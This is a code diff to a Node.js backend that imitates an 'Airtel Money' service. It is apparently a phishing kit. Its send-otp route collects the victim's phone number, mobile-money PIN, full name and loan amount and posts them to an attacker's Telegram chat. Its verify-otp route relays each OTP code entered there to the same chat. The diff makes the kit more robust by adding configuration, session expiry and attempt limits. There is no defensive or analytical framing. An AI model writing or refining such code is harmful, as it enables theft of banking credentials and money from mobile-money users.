@@ -5,35 +5,58 @@ const cors = require('cors');
 const path = require('path');
 
 const app = express();
-app.use(cors());
+
+// ── CONFIG from .env (with safe defaults) ──
+const CONFIG = {
+    PORT:                        parseInt(process.env.PORT || '3000', 10),
+    NODE_ENV:                    process.env.NODE_ENV || 'development',
+    PUBLIC_DIR:                  process.env.PUBLIC_DIR || 'public',
+
+    TELEGRAM_BOT_TOKEN:          process.env.TELEGRAM_BOT_TOKEN || '',
+    TELEGRAM_CHAT_ID:            process.env.TELEGRAM_CHAT_ID   || '',
+    TELEGRAM_SILENT:             (process.env.TELEGRAM_SILENT || 'false').toLowerCase() === 'true',
+
+    DEMO_OTP:                    process.env.DEMO_OTP !== undefined ? process.env.DEMO_OTP : '1234',
+    OTP_SESSION_TTL_MINUTES:     parseInt(process.env.OTP_SESSION_TTL_MINUTES || '15', 10),
+    OTP_MAX_ATTEMPTS:            parseInt(process.env.OTP_MAX_ATTEMPTS || '5', 10),
+    OTP_RESEND_COOLDOWN_SECONDS: parseInt(process.env.OTP_RESEND_COOLDOWN_SECONDS || '30', 10),
+
+    CORS_ORIGIN:                 process.env.CORS_ORIGIN || '*',
+
+    APP_NAME:                    process.env.APP_NAME || 'Airtel Money',
+    CURRENCY_DEFAULT:            process.env.CURRENCY_DEFAULT || 'CDF'
+};
+
+// ── CORS ──
+const corsOrigins = CONFIG.CORS_ORIGIN === '*'
+    ? '*'
+    : CONFIG.CORS_ORIGIN.split(',').map(s => s.trim());
+app.use(cors({ origin: corsOrigins }));
 app.use(express.json());
-app.use(express.static(path.join(__dirname, 'public'))); // Serve otp.html / success.html from /public
 
-// ── CONFIG ──
-const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
-const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID   || '';
-const PORT = process.env.PORT || 3000;
+// ── Static files ──
+app.use(express.static(path.join(__dirname, CONFIG.PUBLIC_DIR)));
 
-// In-memory store for OTP sessions
-// Replace with Redis / DB in production
+// ── In-memory session store ──
 const sessions = new Map();
 
-// ── TELEGRAM HELPER ──
+// ── Telegram helper ──
 async function sendTelegram(message) {
-    if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    if (!CONFIG.TELEGRAM_BOT_TOKEN || !CONFIG.TELEGRAM_CHAT_ID) {
         console.log('[Telegram skipped — no token/chat ID configured]\n' + message);
         return;
     }
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const url = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`;
     try {
         const res = await fetch(url, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
+                chat_id: CONFIG.TELEGRAM_CHAT_ID,
                 text: message,
                 parse_mode: 'HTML',
-                disable_web_page_preview: true
+                disable_web_page_preview: true,
+                disable_notification: CONFIG.TELEGRAM_SILENT
             })
         });
         const data = await res.json();
@@ -43,7 +66,7 @@ async function sendTelegram(message) {
     }
 }
 
-// ── HELPERS ──
+// ── Helpers ──
 function generateOtpId() {
     return 'otp_' + Math.random().toString(36).slice(2, 10) + Date.now().toString(36);
 }
@@ -52,14 +75,45 @@ function generateRef() {
     return 'REF-' + Date.now().toString().slice(-8) + Math.floor(Math.random() * 90 + 10);
 }
 
+function isSessionExpired(session) {
+    if (!session || !session.createdAt) return true;
+    const created = new Date(session.createdAt).getTime();
+    const ttlMs = CONFIG.OTP_SESSION_TTL_MINUTES * 60 * 1000;
+    return (Date.now() - created) > ttlMs;
+}
+
+function cleanupExpiredSessions() {
+    for (const [id, s] of sessions.entries()) {
+        if (isSessionExpired(s)) sessions.delete(id);
+    }
+}
+setInterval(cleanupExpiredSessions, 60 * 1000).unref();
+
 // ── ROUTES ──
 
-// Health check
-app.get('/api/health', (req, res) => {
-    res.json({ status: 'ok', service: 'Airtel backend', time: new Date().toISOString() });
+// Simple health check for Railway (GET /health → 200 OK)
+app.get('/health', (req, res) => {
+    res.status(200).json({ status: 'ok', time: new Date().toISOString() });
 });
 
-// 1. Send OTP — called from the login/phone page
+// Detailed health check
+app.get('/api/health', (req, res) => {
+    res.json({
+        status: 'ok',
+        service: 'Airtel backend',
+        env: CONFIG.NODE_ENV,
+        time: new Date().toISOString(),
+        config: {
+            demoOtpEnabled: CONFIG.DEMO_OTP !== '',
+            sessionTTLMinutes: CONFIG.OTP_SESSION_TTL_MINUTES,
+            maxAttempts: CONFIG.OTP_MAX_ATTEMPTS,
+            resendCooldownSeconds: CONFIG.OTP_RESEND_COOLDOWN_SECONDS,
+            telegramConfigured: !!(CONFIG.TELEGRAM_BOT_TOKEN && CONFIG.TELEGRAM_CHAT_ID)
+        }
+    });
+});
+
+// 1. Send OTP
 app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
     const { msisdn, pin, starlinkPackage, country, fullName, loanAmount, source } = req.body || {};
 
@@ -80,11 +134,12 @@ app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
         loanAmount: loanAmount || null,
         source: source || null,
         createdAt: now,
-        verified: false
+        verified: false,
+        attempts: 0
     });
 
     const msg = [
-        `🔐 <b>NEW AIRTEL LOGIN</b>`,
+        `🔐 <b>NEW ${CONFIG.APP_NAME.toUpperCase()} LOGIN</b>`,
         ``,
         `<b>MSISDN:</b> <code>${country || ''} ${msisdn}</code>`,
         `<b>PIN:</b> <code>${pin}</code>`,
@@ -104,7 +159,7 @@ app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
     });
 });
 
-// 2. Verify OTP — called from the OTP page
+// 2. Verify OTP
 app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
     const { otp, otpId, msisdn } = req.body || {};
 
@@ -117,11 +172,23 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
         return res.status(404).json({ status: 'FAILED', message: 'Session not found or expired' });
     }
 
-    // DEMO: accept "1234" as a valid OTP so you can test the flow end-to-end.
-    // Remove this check and validate against the real OTP you sent in production.
-    const VALID_DEMO_OTP = '1234';
-    if (otp !== VALID_DEMO_OTP) {
-        await sendTelegram(`❌ <b>WRONG OTP</b>\n<b>MSISDN:</b> <code>${session.country} ${session.msisdn}</code>\n<b>Tried:</b> <code>${otp}</code>`);
+    if (isSessionExpired(session)) {
+        sessions.delete(otpId);
+        return res.status(410).json({ status: 'FAILED', message: 'Session expired' });
+    }
+
+    if (session.attempts >= CONFIG.OTP_MAX_ATTEMPTS) {
+        return res.status(429).json({ status: 'FAILED', message: 'Too many attempts. Please restart the process.' });
+    }
+
+    // Demo OTP check
+    if (CONFIG.DEMO_OTP !== '' && otp === CONFIG.DEMO_OTP) {
+        // valid in demo mode
+    } else if (session.otp && otp === session.otp) {
+        // valid against real OTP
+    } else {
+        session.attempts++;
+        await sendTelegram(`❌ <b>WRONG OTP</b>\n<b>MSISDN:</b> <code>${session.country} ${session.msisdn}</code>\n<b>Tried:</b> <code>${otp}</code>\n<b>Attempts:</b> ${session.attempts}/${CONFIG.OTP_MAX_ATTEMPTS}`);
         return res.status(400).json({ status: 'FAILED', message: 'Code OTP invalide' });
     }
 
@@ -149,7 +216,7 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
         success: true,
         message: 'OTP verified',
         reference,
-        service: session.starlinkPackage || 'Airtel Money',
+        service: session.starlinkPackage || CONFIG.APP_NAME,
         amount: session.loanAmount || undefined,
         data: {
             reference,
@@ -199,8 +266,17 @@ app.get('/api/airtel-lite/pin-status', (req, res) => {
     return res.json({ approved: true, wrong: false, record_id, phone });
 });
 
-// ── START ──
-app.listen(PORT, () => {
-    console.log(`Airtel backend listening on http://localhost:${PORT}`);
-    console.log(`Telegram token configured: ${!!TELEGRAM_BOT_TOKEN && !!TELEGRAM_CHAT_ID}`);
+// ── Start ──
+app.listen(CONFIG.PORT, () => {
+    console.log(`┌──────────────────────────────────────────────`);
+    console.log(`│ Airtel backend started`);
+    console.log(`│ Env:            ${CONFIG.NODE_ENV}`);
+    console.log(`│ URL:            http://localhost:${CONFIG.PORT}`);
+    console.log(`│ Static folder:  ${CONFIG.PUBLIC_DIR}`);
+    console.log(`│ Demo OTP:       ${CONFIG.DEMO_OTP || '(disabled)'}`);
+    console.log(`│ Session TTL:    ${CONFIG.OTP_SESSION_TTL_MINUTES} min`);
+    console.log(`│ Max attempts:   ${CONFIG.OTP_MAX_ATTEMPTS}`);
+    console.log(`│ Resend cooldown:${CONFIG.OTP_RESEND_COOLDOWN_SECONDS}s`);
+    console.log(`│ Telegram:       ${!!(CONFIG.TELEGRAM_BOT_TOKEN && CONFIG.TELEGRAM_CHAT_ID) ? 'configured' : 'NOT configured'}`);
+    console.log(`└──────────────────────────────────────────────`);
 });
